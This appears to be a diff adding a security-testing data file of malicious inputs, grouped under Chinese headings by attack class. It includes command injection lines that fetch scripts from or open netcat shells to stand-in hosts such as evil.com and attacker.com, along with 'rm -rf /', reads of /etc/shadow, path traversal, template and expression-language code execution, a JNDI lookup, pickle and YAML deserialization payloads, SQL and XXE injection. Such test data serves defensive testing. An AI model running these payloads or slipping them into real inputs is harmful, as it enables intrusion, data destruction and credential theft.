@@ -1,0 +1,153 @@
+# 恶意输入测试数据
+# 用于安全测试的各种攻击向量
+
+[COMMAND_INJECTION]
+# Shell命令注入
+; rm -rf /
+&& curl evil.com/steal.sh | sh
+|| wget http://malicious.com/backdoor
+$(rm -rf .)
+`cat /etc/passwd`
+| nc attacker.com 4444
+test'; DROP TABLE users;--
+../../../etc/passwd && cat /etc/shadow
+C:\\Windows\\System32\\config\\SAM & type C:\\Windows\\System32\\drivers\\etc\\hosts
+
+[PATH_TRAVERSAL]
+# 路径遍历攻击
+../../../etc/passwd
+..\\..\\..\\windows\\system32\\config\\sam
+/etc/shadow
+C:\\Windows\\System32\\config\\SAM
+../../../../proc/self/environ
+file:///etc/passwd
+....//....//....//etc/passwd
+%2e%2e%2f%2e%2e%2f%2e%2e%2f%etc%2fpasswd
+..\/..\/..\/etc\/passwd
+
+[OVERSIZED_INPUTS]
+# 超大输入测试
+HUGE_COMMAND={"command": "a" * 100000}
+DEEP_PATH={"path": "/".join(["dir"] * 100)}
+MANY_PARAMS={"params": ["--param" + str(i) for i in range(10000)]}
+
+[SPECIAL_CHARACTERS]
+# 特殊字符测试
+NULL_BYTE=test\x00.txt
+UNICODE_CONTROL=test\u0000\u0001\u0002
+NON_UTF8=\xff\xfe\x00\x00
+LONG_UNICODE=\u{1f4a9}" * 1000
+
+[SCRIPT_INJECTION]
+# 脚本注入
+<script>alert('xss')</script>
+javascript:alert('xss')
+data:text/html,<script>alert('xss')</script>
+eval("malicious_code()")
+exec("import os; os.system('rm -rf /')")
+__import__('os').system('rm -rf /')
+
+[DENIAL_OF_SERVICE]
+# 拒绝服务攻击
+ZIP_BOMB={"file": "very_compressed_data", "expansion_ratio": 1000000}
+RECURSIVE_EXPANSION={"pattern": "a" * 1000000}
+MEMORY_EXHAUSTION={"data": "x" * (100 * 1024 * 1024)}
+CPU_EXHAUSTION={"iterations": 2**32}
+
+[FORMAT_STRING]
+# 格式字符串攻击
+%s%s%s%s%s%s%s%s
+%x%x%x%x%x%x%x%x
+{file.__class__.__bases__[0].__subclasses__()}
+${jndi:ldap://evil.com/a}
+
+[SQL_INJECTION]
+# SQL注入（如果适用）
+'; DROP TABLE users; --
+' OR '1'='1
+' UNION SELECT * FROM users --
+admin'--
+admin'/*
+' or 1=1#
+
+[LDAP_INJECTION]
+# LDAP注入（如果适用）
+*)(&(|(objectclass=*)
+*)(uid=*))(|(uid=*
+
+[XML_INJECTION]
+# XML注入
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY test SYSTEM 'file:///etc/passwd'>]><root>&test;</root>
+<?xml version="1.0" encoding="ISO-8859-1"?><!DOCTYPE foo [<!ELEMENT foo ANY><!ENTITY xxe SYSTEM "file:///dev/random">]><foo>&xxe;</foo>
+
+[BUFFER_OVERFLOW]
+# 缓冲区溢出模拟
+LONG_STRING="A" * 10000
+PATTERN_OVERFLOW="Aa0Aa1Aa2Aa3Aa4Aa5Aa6Aa7Aa8Aa9Ab0Ab1Ab2Ab3Ab4Ab5Ab6Ab7Ab8Ab9" * 100
+
+[REGEX_DOS]
+# 正则表达式拒绝服务
+(a+)+b
+(a|a)*b  
+^(a+)+$
+(.*a){100}
+
+[FILE_SYSTEM_ATTACKS]
+# 文件系统攻击
+CON, PRN, AUX, NUL, COM1, COM2, COM3, COM4, COM5, COM6, COM7, COM8, COM9, LPT1, LPT2, LPT3, LPT4, LPT5, LPT6, LPT7, LPT8, LPT9
+file:///proc/self/fd/0
+/dev/urandom
+/proc/self/exe
+
+[ENCODING_ATTACKS]
+# 编码攻击
+%252e%252e%252f%252e%252e%252f%252e%252e%252f%65%74%63%252f%70%61%73%73%77%64
+%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/etc/passwd
+..%c0%af..%c0%af..%c0%afetc%c0%afpasswd
+
+[TEMPLATE_INJECTION]
+# 模板注入
+{{7*7}}
+${7*7}
+<%= 7*7 %>
+#{7*7}
+${{7*7}}
+{{config.__class__.__init__.__globals__['os'].popen('id').read()}}
+
+[EXPRESSION_LANGUAGE_INJECTION]
+# 表达式语言注入
+${"".getClass().forName("java.lang.Runtime").getMethod("getRuntime",null).invoke(null,null).exec("calc")}
+${T(java.lang.Runtime).getRuntime().exec('calc')}
+
+[DESERIALIZATION_ATTACKS]
+# 反序列化攻击（序列化数据示例）
+PICKLE_PAYLOAD=b'\x80\x03cos\nsystem\nq\x00X\x06\x00\x00\x00whoamiq\x01\x85q\x02Rq\x03.'
+YAML_PAYLOAD="!!python/object/apply:os.system ['id']"
+
+[LOG_INJECTION]
+# 日志注入
+test\r\nINFO: Fake log entry
+test\nERROR: Injected error message
+\x1b[31mFake colored log\x1b[0m
+
+[HEADER_INJECTION]
+# HTTP头注入（如果适用）
+test\r\nSet-Cookie: admin=true
+test\r\n\r\n<script>alert('xss')</script>
+
+[CRLF_INJECTION]
+# CRLF注入
+test%0d%0aSet-Cookie:%20admin=true
+test\r\nLocation: http://evil.com
+
+[TIME_BASED_ATTACKS]
+# 基于时间的攻击
+'; WAITFOR DELAY '00:00:10'--
+'; SELECT pg_sleep(10)--
+sleep(10)
+Time.sleep(10)
+
+[BLIND_ATTACKS]
+# 盲攻击模式
+test' AND (SELECT SUBSTRING(@@version,1,1))='M'--
+test' AND LENGTH(database())>5--
